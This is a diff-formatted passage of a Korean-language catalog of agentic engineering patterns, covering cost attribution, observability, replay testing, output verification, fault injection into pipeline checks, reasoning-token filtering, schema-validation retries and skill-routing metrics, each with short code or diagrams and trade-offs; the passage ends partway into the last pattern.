+- 프로덕션의 예산 소진은 비싸고 시끄럽지만, 같은 부하를 시뮬레이터에서 재생하면 싸고 조용함
+
+### Avoid when
+
+- 큐가 없고 요청당 단순 비용 상한만 있는 단일 에이전트
+- 비용 분포를 알 수 없는 워크로드. 이 경우 시뮬레이션은 입력한 가정을 다시 말할 뿐임
+
+### Trade-offs: Pros
+
+- 가장 비싼 예산 버그 발견 방법(프로덕션)을 가장 싼 방법(결정적 재생)으로 바꿈
+- 우선순위 정책의 공정성을 리뷰의 주장이 아니라 테스트 가능한 속성으로 만듦
+- 고정 seed로 재현 가능한 실패를 만들어 수정을 검증할 수 있음
+
+### Trade-offs: Cons
+
+- 판정은 워크로드 모델만큼만 정확함. 비용 모델이 현실과 멀면 거짓 확신을 줄 수 있음
+- 시나리오 유지에 계속 비용이 듦. 오래된 시나리오는 조용히 실제 워크로드를 대표하지 못하게 됨
+- 에이전트가 아니라 정책을 검증함. 자기 사용량을 잘못 보고하는 에이전트는 시뮬레이터에서 보이지 않음
+
+---
+
+## Intent-Level Cost Attribution
+
+`intent-level-cost-attribution` · [View Original →](https://agentic-patterns.com/patterns/intent-level-cost-attribution/)
+
+> 모든 LLM 호출을 호출 시점에 그 호출을 일으킨 projectId/intentId/user 키에 기록함. 그래서 비용을 불투명한 총액이 아니라 작업 단위로 조회하고 통제함.
+
+### Diagrams & Code
+
+```javascript
+on_model_call(agent, model, input_tokens, output_tokens, intent, project, user):
+    cost = price(model, input_tokens, output_tokens)
+    ledger.append({
+      model, tokens, cost,
+      projectId: project, intentId: intent, userId: user,
+      metadata, timestamp
+    })   # atomic write
+
+when budget_question_arises:
+    report(by="intent")   # find the top spenders by work item
+    report(by="user")     # separate fleet load from individual demand
+```
+
+### Problem
+
+에이전트 fleet은 LLM 예산을 계속, 불투명하게 씀. 청구액이 급증하거나 예산 상한에 걸리면 운영자는 얼마를 썼는지는 알지만 어떤 작업이 원인인지는 모름. 일일 총액은 지출이 잘못된 retry loop, 한 사용자의 비정상 사용, 조용히 커진 특정 intent, fleet 전체의 기본 부하 중 어디서 왔는지 숨김.
+
+### Solution
+
+모든 모델 호출을 호출 시점에 원인 intent에 귀속함. 각 사용 기록은 projectId, intentId, userId 세 부분의 attribution 키와 model, token 수, 선택적 metadata를 가짐. 비용은 모델별 가격으로 기록 시점에 계산함. Tracker가 사용 이벤트를 가격이 붙은 비용 기록으로 바꾸고, Storage가 atomic write로 ledger를 보호함. Reporting API는 project, intent, user별 집계를 제공하고, CLI는 서버 시작과 리포트 생성을 담당함. attribution 키를 필수로 두어 귀속되지 않은 지출이 숨지 못하게 함.
+
+### When to use
+
+- 여러 에이전트, 사용자, intent가 하나의 모델 예산을 공유하고 누군가 지출을 설명해야 함
+- 예산 상한이 있거나 계획 중이고, 모든 작업을 똑같이 제한하지 않고 비싼 특정 작업에 적용해야 함
+- prompt, model, workflow 변경 후 비용 회귀를 원인 intent로 좁혀야 함
+
+### Avoid when
+
+- 사용자 한 명, 에이전트 하나, 예산 통제 없음. 일일 총액으로 충분함
+- 호출 지점이 intent나 project를 지정할 수 없고, orchestration 계층에 attribution 키를 전달하기 어려움
+
+### Trade-offs: Pros
+
+- 불투명한 총액을 조회 가능한 ledger로 바꿈. 비용 질문이 조사가 아니라 조회가 됨
+- 비싼 특정 intent를 상한, 제한, 리팩터링하는 표적 비용 통제가 가능함
+- 호출 시점 기록은 사후 재구성으로 복구할 수 없는 intent를 보존함
+
+### Trade-offs: Cons
+
+- 계측 비용: 모든 호출 지점이 attribution 키를 제공해야 하고, 잘못된 키는 리포트를 조용히 오염시킴
+- 짧게 사는 intent가 많으면 attribution cardinality가 폭증함. 유용하려면 집계 설계가 필요함
+- ledger 자체가 저장하고 보존해야 할 상태이며, 규모가 커지면 별도 저장 문제가 됨
+
+---
+
+## LLM Observability
+
+`llm-observability` · [View Original →](https://agentic-patterns.com/patterns/llm-observability/)
+
+> 에이전트 실행을 LLM observability 플랫폼으로 보내 각 LLM 호출과 도구 사용의 span 수준 trace, 그리고 비용, 지연, 성공률 집계 지표를 얻음.
+
+### Diagrams & Code
+
+```mermaid
+graph LR
+    A[Agent Run] --> B[Observability SDK]
+    B --> C[Span: LLM Call 1]
+    B --> D[Span: Tool Use]
+    B --> E[Span: LLM Call 2]
+    C --> F[Trace UI]
+    D --> F
+    E --> F
+    F --> G[Debug View]
+
+    style F fill:#e8f5e9,stroke:#388e3c,stroke-width:2px
+```
+
+```python
+from ddtrace import tracer
+
+# Automatically traces LLM calls
+@tracer.wrap("agent_workflow")
+def run_agent(query):
+    result = agent.run(query)
+    # Each LLM call, tool use becomes a span
+    return result
+```
+
+### Problem
+
+에이전트는 비결정성을 가져옴. 같은 입력이 다른 출력을 낼 수 있음. 에이전트가 최적이 아닌 동작을 하면, prompt 모호성 때문이어도 사용자는 버그로 보고함. 이를 디버깅하려면 복잡한 다단계 workflow를 추적해야 하지만, CloudWatch나 Lambda log 같은 표준 logging은 탐색하기 어려움.
+
+### Solution
+
+Datadog LLM Observability, LangSmith 같은 LLM observability 플랫폼을 통합해 에이전트 workflow를 span 수준으로 추적함. raw log를 뒤지지 않고 각 실행 단계를 시각 UI로 봄. 핵심 기능은 span 시각화, 사용자 입력부터 최종 출력까지의 workflow 연결, 비용/지연/성공률 dashboard, 엔지니어가 아닌 사람의 디버깅, event sourcing, OpenTelemetry GenAI와 OpenInference 기반의 vendor 중립 tracing임. 통합 단계는 플랫폼 선택, SDK 설치, workflow/user/environment 태그 설정, 더 넓은 팀에 접근 권한 부여 순서임.
+
+### When to use
+
+- 다단계 에이전트 workflow를 raw log로 디버깅하기 어려움
+- 엔지니어가 아닌 사람도 workflow 실행을 살펴봐야 함
+- 팀이 실행 전반의 비용, 지연, 성공 지표가 필요함
+
+### Avoid when
+
+- 에이전트 동작이 없는 단순하고 결정적인 도구
+- 표준 log로 충분한 단일 단계 작업
+- 예산이 observability 비용을 감당하지 못함
+
+### Trade-offs: Pros
+
+- 복잡한 workflow를 시각적으로 탐색해 빠르게 디버깅함
+- log 권한 없이 더 넓은 팀이 디버깅할 수 있음. 단, 원래 배포에서는 기술 조직으로 접근을 제한함
+- 많은 실행에 걸친 패턴을 집계 지표로 봄
+- 실행의 어느 단계든 span 수준으로 자세히 봄
+
+### Trade-offs: Cons
+
+- observability 플랫폼에 vendor 종속됨
+- 엔터프라이즈 observability는 비쌀 수 있음
+- 지연이 추가됨(보통 작음)
+- 가시성과 보안 사이의 접근 제어 균형이 필요함
+
+---
+
+## Orchestration Prompt-Writing Benchmark
+
+`orchestration-prompt-writing-benchmark` · [View Original →](https://agentic-patterns.com/patterns/orchestration-prompt-writing-benchmark/)
+
+> orchestrator가 sub-agent prompt에 올바른 정보 조각을 올바른 역할에 주는지를 최종 작업 성공과 분리해 채점함.
+
+### Diagrams & Code
+
+```mermaid
+graph TD
+    A[Task + Topology Spec] --> B[Orchestrator LLM]
+    B --> C1[Sub-agent Prompt: Role 1]
+    B --> C2[Sub-agent Prompt: Role 2]
+    B --> C3[Sub-agent Prompt: Role N]
+    C1 --> D[Fragment Assignment Scorer]
+    C2 --> D
+    C3 --> D
+    D --> E[Per-topology accuracy / leakage report]
+```
+
+### Problem
+
+multi-agent 시스템은 orchestrator가 작업 정보를 sub-agent 역할별로 정확히 나누는 데 의존한다. end-to-end eval과 topology 정의는 이 hand-off 단계가 맞다고 가정하지만 직접 검사하지 않는다. sub-agent는 불완전하거나 범위가 틀린 prompt로도 작업을 어느 정도 해내므로, 더 어려운 작업이나 낯선 topology로 확장할 때까지 orchestration 버그가 숨는다.
+
+### Solution
+
+올바른 sub-agent prompt 작성을 최종 성공과 별개의 기술로 benchmark한다. 1) 작업에 필요한 ground-truth 정보 조각과 각 조각이 필요한 역할을 정의한다. 2) orchestrator LLM이 작업을 분해하고 topology의 모든 역할에 실제 prompt 텍스트를 쓰게 한다. 3) 각 prompt를 recall(필요 조각 수신), leakage(보면 안 되는 조각 차단), assignment accuracy(올바른 역할로 전달) 기준으로 채점한다. 4) topology별로 점수를 집계해 품질이 떨어지는 곳을 찾는다. chain과 star보다 tree나 mesh topology에서 부담이 크다. 이 방식은 hand-off 단계 자체에 대한 unit test에 가깝다.
+
+### When to use
+
+- 고정되거나 변하는 communication topology를 가진 multi-agent 시스템을 만들 때
+- orchestrator 실패가 특정 sub-agent 문제인지 잘못된 hand-off prompt 문제인지 구분하기 어려울 때
+- end-to-end eval이 이미 있지만 조용한 품질 저하가 계속 보일 때
+
+### Avoid when
+
+- 위임이 없는 single-agent 시스템
+- topology가 단순함(sub-agent 하나, 왕복 한 번)
+
+### Trade-offs: Pros
+
+- end-to-end eval이 엉뚱한 sub-agent 탓으로 돌리는 위임 품질 버그를 분리함
+- topology별 채점으로 단순 chain/star를 넘어 확장할 때 어디서 품질이 떨어지는지 보여줌
+- 확장 비용이 낮음: 새 scenario는 (topology, fragments, ground-truth assignment) 묶음일 뿐임
+
+### Trade-offs: Cons
+
+- scenario마다 ground-truth 조각/역할 배정을 직접 작성해야 하며 새 도메인으로 자동 확장되지 않음
+- 단일 benchmark이므로 독립 재현 전까지 절대 점수는 방향 참고용임
+- end-to-end eval을 대체하지 못함: 여기서 점수가 좋아도 나쁜 tool이나 모델 때문에 실패할 수 있음
+
+---
+
+## Out-of-Process Provider-Boundary Replay
+
+`out-of-process-provider-boundary-replay` · [View Original →](https://agentic-patterns.com/patterns/out-of-process-provider-boundary-replay/)
+
+> agent 실행을 프로세스 밖에서 모델 provider HTTP 경계에서 기록하고, 그 바이트를 다시 제공해 provider 호출 없이 agent가 자기 로직을 재실행하게 함.
+
+### Diagrams & Code
+
+```text
+record:  agent ──HTTP──▶ [proxy: forward + store] ──▶ provider
+replay:  agent ──HTTP──▶ [proxy: match + serve from trace]     ✗ provider
+```
+
+### Problem
+
+agent 세션은 재현 비용이 크다. 재실행은 토큰과 네트워크가 필요하고 모델이 같은 선택을 다시 한다는 보장이 없다. 보통의 해결책인 framework instrumentation은 framework마다 따로 필요하고, 실제 트래픽이 아닌 해석된 객체를 기록하며, 예상하지 못한 필드를 놓치고, 테스트 대상 프로그램 자체를 바꾼다.
+
+### Solution
+
+한 층 아래, 한 프로세스 밖인 agent와 모델 provider 사이 HTTP 경계에서 agent가 모르는 proxy로 기록한다. 1) agent를 child process로 실행하고 그 프로세스에만 OPENAI_BASE_URL, ANTHROPIC_BASE_URL 같은 origin 변수를 설정한다. 2) streaming frame과 tool-call 인자를 포함해 request와 response를 원본 바이트 그대로 저장한다. 3) 기록 전 working tree, tool fixture, 설정을 복원하고 일회용 sandbox에서 proxy를 replay 모드로 두어 같은 명령을 다시 실행한다. agent는 자기 로직과 tool dispatch를 실행하고 provider 응답만 trace에서 온다. 4) 재생 request가 바이트 단위로 다르면 숨기지 않고 차이를 보고한다. strict regression 모드에서는 불일치나 누락 시 provider fallback 없이 중단한다.
+
+### When to use
+
+- agent 재실행이 비싸거나 느릴 때
+- 버그가 unit test가 아닌 전체 세션에서만 재현될 때
+- framework가 직접 만든 instrumentation보다 빨리 바뀔 때
+
+### Avoid when
+
+- agent가 live 모델에 닿아야 할 때(예: prompt 변경 테스트)
+- 실행의 tool call이 파괴적이고 sandbox가 없을 때
+- provider 트래픽이 프로세스 밖으로 나가지 않을 때(모델 내장 또는 in-process stub)
+
+### Trade-offs: Pros
+
+- 작성하거나 유지할 instrumentation이 없고 agent 코드가 그대로임
+- 아무도 모델링하지 않은 필드까지 실제 전송 내용을 기록함
+- replay는 비용과 key가 필요 없어 CI와 버그 리포트에 적합함
+- 구조상 framework와 무관함
+
+### Trade-offs: Cons
+
+- provider egress 차단은 sandbox가 아님: agent는 기록된 tool call을 실제로 실행하므로 curl 같은 tool은 다시 네트워크에 접근함
+- prompt 내부의 비결정성(timestamp, 절대 경로, session id)이 divergence로 나타나므로 숨기지 않는 대응책이 필요함
+- origin이 내장되었거나 인증서를 pin하는 client는 사용자가 신뢰하는 TLS intercept 없이는 다룰 수 없음
+- trace는 전체 대화 기록이므로 기록한 대화만큼 민감함
+
+---
+
+## Output Verification Loop
+
+`output-verification-loop` · [View Original →](https://agentic-patterns.com/patterns/output-verification-loop/)
+
+> LLM 출력에서 개별 claim을 추출해 각각 evidence 출처와 대조하고, 결과로 행동하기 전에 claim별 trust score를 반환해 검증함.
+
+### Diagrams & Code
+
+```javascript
+output = agent.generate(prompt)
+result = verify(output, context)
+
+if result.trust_score >= threshold:
+    proceed(output)
+else:
+    retry_with_feedback(result.flagged_claims)
+```
+
+### Problem
+
+LLM agent는 사실 오류, 지어낸 인용, 근거 없는 claim을 자신 있게 출력한다. multi-agent pipeline에서는 한 agent의 hallucination이 다른 agent의 입력이 되어 문제가 커진다. 일반 reflection loop는 문체 문제는 잡지만 외부 evidence에 근거하지 않아 사실 오류가 그대로 통과한다.
+
+### Solution
+
+생성과 행동 사이에 검증 단계를 넣는다. 1) Claim extraction: LLM 출력을 개별 atomic claim으로 나눈다. 2) Evidence retrieval: claim마다 API, knowledge base, RAG store 같은 권위 있는 출처에서 지지하거나 반박하는 evidence를 가져온다. 3) Scoring: evidence 일치도로 claim별 trust score를 매기고 전체 출력의 종합 신뢰도를 반환한다. agent나 orchestrator는 점수로 진행, 수정 prompt로 재시도, 사람에게 escalation 중 하나를 정한다. multi-agent 시스템에서는 agent 간 hand-off마다 검증해 오류 전파를 막고, 서명·timestamp가 있는 verification receipt로 audit trail을 남긴다.
+
+### When to use
+
+- agent 출력이 의사결정이나 하위 agent로 이어질 때
+- hallucination 위험이 무시할 수 없을 때
+- compliance상 audit trail이 필요할 때
+
+### Avoid when
+
+- 사실 claim이 없는 순수 창작 출력
+- latency 예산이 500ms 미만일 때
+
+### Trade-offs: Pros
+
+- reflection loop가 놓치는 사실 오류를 잡음
+- 단순 pass/fail 대신 정량화된 신뢰도를 제공함
+- receipt로 audit trail을 남김
+- multi-agent pipeline 전반에 조합 가능함
+
+### Trade-offs: Cons
+
+- 검증 호출마다 latency가 추가됨
+- evidence 품질이 검증 품질의 한계가 됨
+- 도메인에 맞는 evidence 출처가 필요함
+
+---
+
+## Own-Check Fault Injection
+
+`own-check-fault-injection` · [View Original →](https://agentic-patterns.com/patterns/own-check-fault-injection/)
+
+> 실행 중인 agent pipeline 안에 통제된 fault를 심고, pipeline 자체 check가 detection act를 내는지 채점함. detected, reacted, recovered를 별도 판정으로 유지함.
+
+### Problem
+
+Multi-agent pipeline은 reviewer agent, guardrail callback, escalation interrupt, orchestrator progress ledger 같은 자체 품질 장치 뒤에 실제 작업을 두는 경우가 많음. 그 바탕에는 "pipeline 중간에 문제가 생기면 어떤 check가 잡아낼 것"이라는 가정이 있지만, 이 가정은 거의 검증되지 않음. End-to-end pass rate는 좋은 답이 나왔는지만 알려 줄 뿐, 잘못된 입력을 무언가가 알아챘는지는 알려 주지 않음. 손상된 tool result를 조용히 흡수하고도 정답을 내면 dashboard는 녹색이고, capability benchmark와 외부 monitor도 이미 비용을 들인 self-verification이 실제로 작동하는지는 묻지 않음.
+
+### Solution
+
+실행마다 통제된 fault 하나를 live 실행에 주입하고 pipeline에는 알리지 않은 채, pipeline 자체 구성 요소가 한 행동만 채점함. Detection 경로에 외부 monitor를 두지 않음. 첫째, detected(reviewer reject, guardrail block, escalation, 이유가 있는 retry 같은 detection act), reacted(이후의 교정 행동), recovered(최종 출력이 no-fault baseline과 같은 기준 통과)를 독립 축으로 채점하고 섞지 않음. 핵심 지표는 recovered는 true이고 detected는 false인 recovery without detection, 즉 조용한 흡수임. 둘째, framework 문서 기반으로 detection act에 해당하는 surface 목록을 데이터 수집 전에 공개하고 결정적으로 판정하며, LLM judge는 별도 tier로 분리함. 셋째, fault 없이 baseline이 통과한 cell만 채점하고, baseline 실패나 fault 주입 미확인 cell은 miss로 세지 않고 제외 후 항목별 기록함. 대표 operator는 Tool-result corruption, False success, Message alteration, Model downgrade, Stale context, Silent no-op임.
+
+### When to use
+
+- reviewer agent, critic stage, guardrail callback을 배포하고 이를 신뢰성 근거로 삼는 경우
+- "end-to-end pass rate가 높다"보다 강한 보증 근거가 필요한 경우
+- 되돌리기 비싼 side effect를 agent에게 맡기려는 경우
+
+### Avoid when
+
+- 측정할 내부 검증 단계가 없는 single-turn prompt pipeline
+- 주입된 실패에서의 신뢰성이 아닌 capability benchmarking만 필요한 경우
+
+### Trade-offs: Pros
+
+- end-to-end 정확도만으로는 보이지 않는 조용한 흡수(recovery without detection)를 드러냄
+- 사전 공개 mapping과 결정적 판정으로 결과 조작 의심을 막음
+- baseline 검증과 제외 규칙으로 가짜 miss를 방지함
+
+### Trade-offs: Cons
+
+- 비용과 blast radius: 모든 cell이 실제 model 실행이므로 circuit breaker가 필요하고, live side effect가 있는 pipeline에는 주입 금지
+- 측정 도구가 시스템을 교란함: output contract 변경으로 clean-run stall rate가 3/25에서 18/25 seed로 상승한 사례가 있어 no-fault baseline 재실행과 비교 공개가 필요함
+- 텍스트 매칭 판정의 false-positive 하한: clean run에서의 substring 출현 base rate를 함께 측정해야 함
+- 일부 operator는 일부 surface에서 signal이 없음(예: silent model downgrade는 텍스트 report로 감지 불가), 이는 낮은 점수가 아닌 no signal로 보고함
+- Pipeline 형태가 cross-framework 비교를 교란함: 마지막 check 이후 들어간 fault는 structural zero이므로 모든 구성이 구조적으로 감지 가능한 operator만 비교함
+- 결과는 version과 model에 묶임: version을 고정·명시하고 일반화를 자제함
+
+---
+
+## Reasoning-Token Firewall
+
+`reasoning-token-firewall` · [View Original →](https://agentic-patterns.com/patterns/reasoning-token-firewall/)
+
+> agent 결과를 answer 타입 stream event로만 조립함. 섞여 나오는 reasoning token을 문자열 제거 방식으로 걸러내지 않음.
+
+### Diagrams & Code
+
+```javascript
+result = ""
+for event in stream:
+    if event.type == ANSWER:      # e.g. "text" / content / text-block
+        result += event.data
+    # reasoning events ("thought" / reasoning_content) are never read here
+emit(result)
+```
+
+```mermaid
+graph LR
+  S[Model stream] -->|type = answer| R[Result buffer]
+  S -.type = reasoning.-> X[Dropped: never read]
+  R --> A[Artifact: file / memory / notify / next agent]
+```
+
+### Problem
+
+reasoning model은 한 응답에서 비공개 chain-of-thought와 최종 답변이라는 두 종류의 token을 냄. harness가 전체 stream으로 결과를 만든 뒤 문자열 heuristic으로 reasoning을 지우려 하면 결국 누출이 생김. reasoning에는 안정된 구분자가 없고 model과 version마다 형태가 다르며, 한 번만 놓쳐도 원본 chain-of-thought가 파일, memory store, 알림, 다음 agent의 context에 들어감. 이 누출은 겉모양 문제에 그치지 않음. chain-of-thought에는 덜 된 결론, 버린 계획, 민감한 작업 데이터가 자주 들어 있고, 영구 산출물에 들어가면 의도한 답과 구분할 수 없으며 memory와 context를 부풀리고 공개 의도가 없던 내용을 드러낼 수 있음.
+
+### Solution
+
+응답을 typed event로 보고, 지우지 않고 골라냄. provider는 이미 reasoning chunk와 answer chunk를 구분해 label을 붙임(type: "thought" vs type: "text", reasoning_content vs content, thinking block vs text block). 결과는 answer 타입 event만 이어 붙여 조립하고, reasoning 타입 event는 결과 경로에서 아예 읽지 않음. 따라서 firewall은 섞인 텍스트에 대한 사후 filter가 아니라 조립 시점의 구조적 장치임. 선택 방식은 reasoning marker의 blacklist가 아니라 answer 타입 event의 whitelist임(blacklist는 처음 보는 marker에서 열린 채 실패하고, whitelist는 닫힌 채 실패함). 산출물을 조립하는 단일 choke point에서 적용해 파일 쓰기, memory, 알림, 다음 agent 등 모든 하위 소비자가 보장을 그대로 물려받게 하고, harness마다 다른 채널 label을 adapter 안에서 하나의 내부 "answer vs reasoning" 구분으로 정규화함.
+
+### When to use
+
+- harness가 한 응답 안에서 reasoning token과 answer token을 함께 stream하는 경우
+- agent 출력을 commit하거나, memory에 저장하거나, 사용자나 다른 agent에 전달하는 경우
+
+### Avoid when
+
+- model이 별도 reasoning 채널 없이 stream하지 않는 단일 답변을 돌려주는 경우
+- provider가 reasoning chunk와 answer chunk에 label을 안정적으로 붙이지 않는 경우
+
+### Trade-offs: Pros
+
+- 누출을 하나씩 고치지 않고 chain-of-thought 누출 버그 전체 부류를 없앰
+- 깨지기 쉬운 reasoning 구분자 대신 provider의 event 타입에 의존하므로 model과 version 변경에 강함
+- 적용 지점이 하나이고, memory와 산출물을 깨끗하고 작게 유지함
+
+### Trade-offs: Cons
+
+- provider가 채널 label을 정확히 붙여야 함. label이 잘못된 chunk 하나로 무력화됨
+- reasoning이 실제로 필요하면(debugging, 투명성) 별도 opt-in 채널이 필요함. verbose-reasoning-transparency 참고
+- stream하지 않거나 타입이 없는 응답은 구조적 선택을 쓸 수 없어 더 약한 heuristic으로 돌아감
+
+---
+
+## Reliability Problem Map Checklist for RAG and Agents
+
+`wfgy-reliability-problem-map` · [View Original →](https://agentic-patterns.com/patterns/wfgy-reliability-problem-map/)
+
+> RAG 또는 agent 장애마다 고정된 16개 질문의 실패 체크리스트를 실행하고, 결과를 수리 조치에 연결한 뒤, 같은 실패 사례를 다시 테스트함
+
+### Problem
+
+RAG pipeline과 agent 시스템은 진단이 어려운 방식으로 자주 실패함: 누락된 context, 불안정한 검색, 깨지기 쉬운 tool 계약, 데이터 업데이트 후의 불안정한 동작. 팀은 이런 실패를 먼저 prompt 반복 수정이나 모델 설정 조정으로 다루는 경우가 많아, 장애가 무작위로 느껴지고 고치는 비용이 큼. 이 패턴은 모호한 실패를 실행 가능한 수리 경로로 바꾸는 공유되고 반복 가능한 분류 절차의 필요를 다룸.
+
+### Solution
+
+모든 장애 대응의 첫 단계로 고정된 신뢰성 체크리스트(Problem Map)를 사용함. 체크리스트는 반복되는 실패 유형을 4개 영역으로 묶음: 검색 동작, vector / index 동작, prompt와 tool 계약, 배포와 운영 상태. 팀은 실패 사례마다 체크리스트 항목에 답해 장애를 분류함. 확인된 실패는 소수의 수리 조치에 연결하고, 같은 재현 사례로 다시 테스트함. 이를 통해 장애에 대한 일관된 용어가 생기고, 대응이 즉흥적이지 않고 구조적으로 유지됨.
+
+### When to use
+
+- RAG 또는 agent 장애의 진단이 어려울 때
+- 팀이 prompt를 무작위로 바꿔 장애를 고칠 때
+- 팀에 실패 유형을 위한 공통 용어가 필요할 때
+
+### Avoid when
+
+- 자동화된 eval과 metric이 이미 근본 원인을 찾을 때
+- 팀이 전체 분류 순서를 먼저 실행하지 않을 때
+
+### Trade-offs: Pros
+
+- 팀에 흔한 agent/RAG 실패를 위한 공통 언어 제공
+- LLM provider, orchestration stack, vector store에 관계없이 동작
+- 무작정 prompt 변경 대신 목표가 분명한 수정 유도
+- 반복 가능한 장애 이력 생성
+
+### Trade-offs: Cons
+
+- 전체 분류 순서를 먼저 실행하는 규율 필요
+- 자동화된 eval이나 metric을 대체하지 못함
+- 수리 조치는 여전히 기술 stack마다 유지 관리 필요
+
+---
+
+## Schema Validation Retry with Cross-Step Learning
+
+`schema-validation-retry-cross-step-learning` · [View Original →](https://agentic-patterns.com/patterns/schema-validation-retry-cross-step-learning/)
+
+> 실패한 structured output을 validation 오류를 피드백으로 넣어 재시도하고, 이전 step의 최근 오류를 이후 프롬프트에 추가해 같은 실수의 반복을 막는 패턴
+
+### Diagrams & Code
+
+```typescript
+async function invokeWithRetry<T>(
+  ctx: AgentContext,
+  schema: z.ZodType<T>,
+  msgs: Message[],
+  stepIndex: number,
+): Promise<T> {
+  const maxAttempts = 3;
+
+  for (let attempt = 0; attempt < maxAttempts; attempt++) {
+    const result = await ctx.llm.invokeStructured({ schema }, msgs);
+
+    if (result.parsed) {
+      // Success: clear this step's errors so they do not steer later steps
+      ctx.schemaErrors = ctx.schemaErrors.filter((e) => e.stepIndex !== stepIndex);
+      return result.parsed;
+    }
+
+    const error = getZodError(result.rawText);
+
+    // Store for cross-step learning
+    ctx.schemaErrors.push({ stepIndex, error, rawResponse: result.rawText || "", timestamp: Date.now() });
+
+    // Append error feedback for the retry
+    msgs = [
+      ...msgs,
+      { role: "assistant", content: result.rawText },
+      { role: "user", content: `Validation errors:\n${error}\nPlease fix.` },
+    ];
+  }
+
+  throw new SchemaValidationError(`Failed after ${maxAttempts} attempts`, {
+    stepIndex,
+    errors: ctx.schemaErrors.slice(-3),   // Last 3 errors
+  });
+}
+
+function getZodError(rawText: string): string {
+  try {
+    const result = zodSchema.safeParse(JSON.parse(rawText));   // One "path: message" line per issue
+    return result.success ? "" : result.error.issues.map((issue) => `${issue.path.join('.')}: ${issue.message}`).join('\n');
+  } catch {
+    return "Failed to parse as JSON";
+  }
+}
+```
+
+```typescript
+// Before each step, append recent errors to guide the LLM
+const recentErrors = ctx.schemaErrors
+  .slice(-3)                               // Only the last 3, to avoid context bloat
+  .filter((e) => e.stepIndex < stepIndex)  // Only from previous steps
+  .map((e) => `Step ${e.stepIndex}: ${e.error}`)
+  .join('\n');
+
+if (recentErrors) {
+  msgs.push({ role: "system", content: `Recent schema validation errors to avoid:\n${recentErrors}` });
+}
+```
+
+```mermaid
+sequenceDiagram
+    participant LLM as LLM
+    participant V as Zod Validator
+    participant Ctx as Agent Context
+
+    loop Multi-step workflow
+        LLM->>Ctx: Prepare messages with the last 3 errors from earlier steps
+        LLM->>V: Structured output
+        alt Valid
+            V-->>LLM: Success (clear this step's errors)
+        else Invalid (up to 3 attempts)
+            V-->>LLM: Zod error details
+            LLM->>Ctx: Store the error
+            LLM->>LLM: Retry with the error as feedback
+        end
+    end
+```
+
+```typescript
+const ActionSchema = z.object({
+  type: z.enum(['click', 'fill', 'wait', 'scroll']),
+  elementId: z.string().min(1, "elementId is required"),
+  arguments: z.array(z.string()).optional(),
+  confidence: z.number().min(0).max(1),
+});
+
+const StepOutputSchema = z.object({
+  action: ActionSchema,
+  reasoning: z.string().max(500, "Keep reasoning concise"),
+});
+```
+
+```typescript
+const context: AgentContext = {
+  schemaErrors: [],
+  config: {
+    maxValidationAttempts: 3,   // Retry attempts per step
+    errorHistorySize: 10,       // How many errors to keep
+    crossStepErrorCount: 3,     // How many to inject per step
+  },
+};
+```
+
+### Problem
+
+LLM은 기대 schema에 맞는 유효한 structured output을 항상 만들지는 못함. 단일 시도 validation은 고칠 수 있는 실수를 task 실패로 만들고, multi-step workflow에서 문제가 누적됨. 주요 문제는 Zod나 JSON Schema에 맞지 않는 JSON 생성, 한 번의 실패로 workflow 전체 종료, step마다 같은 오류의 독립적 반복, 실패 응답의 context와 비용 소모.
+
+### Solution
+
+실패한 structured output을 validation 오류를 피드백으로 넣어 재시도하고, 이전 step의 최근 오류를 이후 프롬프트에 추가함. agent가 workflow 전체에서 validation 실패로부터 학습함. OpenAI Structured Outputs와 Anthropic structured outputs(2025-11-13 beta 후 정식 제공)는 decoding을 제한해 문법적 schema 위반을 막음. 이 client-side 패턴은 provider에 강제 기능이 없을 때, JSON Schema로 표현할 수 없는 제약(예: 필드 간 비즈니스 규칙)을 검증할 때, cross-step 오류 학습이 유용한 multi-step workflow에서 사용. 업계 관행은 2-3회 재시도이며, 성공 시 해당 step 오류를 지우고 이전 step의 최근 3개 오류만 rolling window로 system 메시지에 포함함.
+
+### When to use
+
+- multi-step workflow가 schema에 맞는 LLM 출력에 의존하는 경우
+- 한 번의 schema 위반이 workflow 전체를 끝내는 경우
+- 같은 validation 오류가 여러 step에서 반복되는 경우
+
+### Avoid when
+
+- API가 structured outputs 또는 tool use로 schema를 server-side에서 강제하는 경우
+- 추가 LLM 호출의 latency나 비용을 감당할 수 없는 경우
+
+### Trade-offs: Pros
+
+- 높은 성공률: 3회 재시도로 structured output 신뢰성이 크게 향상
+- Cross-step 학습: workflow 전체에서 같은 실수 반복 방지
+- 상세한 오류 피드백: Zod 오류가 LLM의 구체적 수정을 안내
+- 디버깅 개선: 오류 기록이 진단 기록이 됨
+- 조절 가능한 균형: 비용과 latency에 맞춰 시도 횟수 조정
+
+### Trade-offs: Cons
+
+- latency, 비용, context 증가: 재시도마다 LLM 호출 추가, 실패 시도도 token 소모, 무제한 오류 기록은 context 비대화
+- 보장 없음: 일부 LLM은 오류로부터 수정에 어려움
+- 복잡성: 유지할 재시도 로직과 오류 상태 증가
+
+---
+
+## Skill Activation as a Precision/Recall Measurement
+
+`skill-activation-as-precision-recall` · [View Original →](https://agentic-patterns.com/patterns/skill-activation-as-precision-recall/)
+
+> 라벨링한 prompt 데이터셋, skill별 precision과 recall, 기준 미달 시 build를 실패시키는 CI threshold로 skill routing을 분류 문제로 측정함.
+
+### Diagrams & Code
+
+```javascript
+{"id": "flow-001", "prompt": "Convert checkout to a .flow process", "expected_skills": ["acme-flow"]}
+{"id": "ins-014", "prompt": "Why is my Insights dashboard empty?",  "expected_skills": ["acme-insights"]}
+{"id": "neg-007", "prompt": "Set up Acme Insights and connect it to our warehouse", "expected_skills": []}
+```
+
+```javascript
+for row in dataset:                      # M prompts
+    trace = run_agent(row.prompt)        # one trace, reused N times
+    for skill in catalog:                # N skills
+        fired    = skill_engaged(trace, skill)     # tool call, or skill-file read
+        expected = (skill in row.expected_skills)
+        confusion[skill][expected][fired] += 1
+```
+
+```yaml
+success_criteria:
+  - type: skill_triggered
+    skill: acme-flow
+    suite_thresholds: { recall: 0.70, precision: 0.90 }
+```
+
+```mermaid
+graph TD
+    A[Labelled prompts<br/>positive + negative rows] --> B[One agent run per prompt]
+    B --> C[Which skills engaged?]
+    C --> D[Per-skill confusion matrix]
+    D --> E[precision / recall / F1]
+    E --> F{Thresholds met?}
+    F -- no --> G[Fail the build]
+    F -- yes --> H[Ship]
+```
+
+### Problem
+
